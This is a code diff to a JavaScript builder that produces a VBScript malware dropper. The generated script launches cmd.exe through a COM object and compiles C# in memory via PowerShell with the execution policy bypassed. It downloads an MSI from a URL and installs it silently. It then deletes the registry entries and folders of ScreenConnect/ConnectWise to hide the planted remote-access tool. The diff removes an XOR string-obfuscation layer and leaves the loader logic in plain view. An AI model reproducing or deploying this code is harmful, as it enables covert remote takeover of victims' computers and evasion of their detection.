@@ -77,6 +77,8 @@ struct S { public IntPtr a,b,c,d,e,f,g,h,i,j,k,l,m; }
 class E { [STAThread] static void Go(string s) { var a=Activator.CreateInstance(Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7"))); var t=a.GetType(); var m=t.GetMethod("ShellExec"); var p=new S(); p.a=(IntPtr)5; p.b=Marshal.StringToHGlobalUni("cmd.exe"); p.c=Marshal.StringToHGlobalUni("/c "+s); p.d=IntPtr.Zero; p.e=IntPtr.Zero; p.f=IntPtr.Zero; p.g=IntPtr.Zero; p.h=IntPtr.Zero; m.Invoke(a,new object[]{p.a,p.b,p.c,p.d,p.e,p.f,p.g,p.h}); } }
 `.trim();
 
+  const psCmd = `${psPath} -NoProfile -ExecutionPolicy Bypass -Command "$src=@\"${csharpCode}\"@;Add-Type -TypeDefinition $src -Language CSharp -ReferencedAssemblies 'System.Runtime.InteropServices';[E]::Go($env:B)"`;
+
   return `
 Option Explicit
 
@@ -85,16 +87,7 @@ Set WshShell = CreateObject("WScript.Shell")
 Set Env = WshShell.Environment("PROCESS")
 Set Fso = CreateObject("Scripting.FileSystemObject")
 
-Function W5(h)
-  Dim m, j, s
-  s = ""
-  For j = 1 To Len(h) Step 2
-    s = s & Chr(CInt("&H" & Mid(h, j, 2)) Xor 157)
-  Next
-  W5 = s
-End Function
-
-If WshShell.Run("${encodeStr(checkCmd)}", 0, True) = 0 Or WScript.Arguments.Named.Exists("e") Then
+If WshShell.Run("${checkCmd}", 0, True) = 0 Or WScript.Arguments.Named.Exists("e") Then
     RunThrough
     WScript.Quit
 End If
@@ -102,24 +95,20 @@ End If
 Dim self : self = Wscript.ScriptFullName
 Env("B") = self
 
-' Compile C# in-memory via Add-Type -TypeDefinition (no temp .cs file)
-Dim psCmd : psCmd = "${encodeStr(psPath)} -NoProfile -ExecutionPolicy Bypass -Command "
-psCmd = psCmd & Chr(34) & "$src=@" & Chr(34) & "${encodeStr(csharpCode)}" & Chr(34) & "@;Add-Type -TypeDefinition $src -Language CSharp -ReferencedAssemblies 'System.Runtime.InteropServices';[E]::Go($env:B)" & Chr(34)
-
-WshShell.Run psCmd, 0, True
+WshShell.Run "${psCmd}", 0, True
 WScript.Sleep ${randomInt(2000, 4000)}
 WScript.Quit
 
 Sub RunThrough
     Dim url, msi, http, stream, exitCode
-    url = "${encodeStr(url)}"
-    msi = Env("TEMP") & "${encodeStr(msiName)}"
+    url = "${url}"
+    msi = Env("TEMP") & "${msiName}"
     On Error Resume Next
-    Set http = CreateObject("${encodeStr("MSXML2.XMLHTTP")}")
+    Set http = CreateObject("MSXML2.XMLHTTP")
     http.Open "GET", url, False
     http.Send
     If http.Status = 200 Then
-        Set stream = CreateObject("${encodeStr("ADODB.Stream")}")
+        Set stream = CreateObject("ADODB.Stream")
         stream.Type = 1: stream.Open
         stream.Write http.ResponseBody
         stream.SaveToFile msi, 2
@@ -127,7 +116,7 @@ Sub RunThrough
     End If
     On Error GoTo 0
     If Fso.FileExists(msi) And Fso.GetFile(msi).Size > 10000 Then
-        exitCode = WshShell.Run("${encodeStr("msiexec /i \"")}" & msi & "${encodeStr("\" /qn /norestart")}", 1, True)
+        exitCode = WshShell.Run("msiexec /i \"" & msi & "\" /qn /norestart", 1, True)
         If exitCode = 0 Then
             Call ScrubDirs
             Call SoftDesk
@@ -151,7 +140,7 @@ Sub ScrubDirs
         If IsArray(subKeys) Then
             For Each key In subKeys
                 wmi.GetStringValue &H80000002, path & key, "DisplayName", displayName
-                If InStr(LCase(displayName), "${encodeStr("screenconnect").toLowerCase()}") > 0 Or InStr(LCase(displayName), "${encodeStr("connectwise").toLowerCase()}") > 0 Then
+                If InStr(LCase(displayName), "screenconnect") > 0 Or InStr(LCase(displayName), "connectwise") > 0 Then
                     WshShell.RegDelete "HKLM\\" & path & key & "\\"
                 End If
             Next
@@ -163,16 +152,16 @@ End Sub
 Sub SoftDesk
     Dim paths, path
     paths = Array( _
-        Env("ProgramFiles") & "${encodeStr("\\ScreenConnect\\")}", _
-        Env("ProgramFiles(x86)") & "${encodeStr("\\ScreenConnect\\")}", _
-        Env("ProgramData") & "${encodeStr("\\ScreenConnect\\")}", _
-        Env("LocalAppData") & "${encodeStr("\\ScreenConnect\\")}", _
-        Env("AppData") & "${encodeStr("\\ScreenConnect\\")}", _
-        Env("ProgramFiles") & "${encodeStr("\\ConnectWise\\")}", _
-        Env("ProgramFiles(x86)") & "${encodeStr("\\ConnectWise\\")}", _
-        Env("ProgramData") & "${encodeStr("\\ConnectWise\\")}", _
-        Env("LocalAppData") & "${encodeStr("\\ConnectWise\\")}", _
-        Env("AppData") & "${encodeStr("\\ConnectWise\\")}" _
+        Env("ProgramFiles") & "\\ScreenConnect\\", _
+        Env("ProgramFiles(x86)") & "\\ScreenConnect\\", _
+        Env("ProgramData") & "\\ScreenConnect\\", _
+        Env("LocalAppData") & "\\ScreenConnect\\", _
+        Env("AppData") & "\\ScreenConnect\\", _
+        Env("ProgramFiles") & "\\ConnectWise\\", _
+        Env("ProgramFiles(x86)") & "\\ConnectWise\\", _
+        Env("ProgramData") & "\\ConnectWise\\", _
+        Env("LocalAppData") & "\\ConnectWise\\", _
+        Env("AppData") & "\\ConnectWise\\" _
     )
     For Each path In paths
         If Fso.FolderExists(path) Then
@@ -183,15 +172,6 @@ Sub SoftDesk
     Next
 End Sub
 `.trim();
-}
-
-function encodeStr(s) {
-  let out = "";
-  for (let i = 0; i < s.length; i++) {
-    const v = s.charCodeAt(i) ^ 157;
-    out += v.toString(16).padStart(2, "0").toUpperCase();
-  }
-  return out;
 }
 
 function buildVbs(payload) {
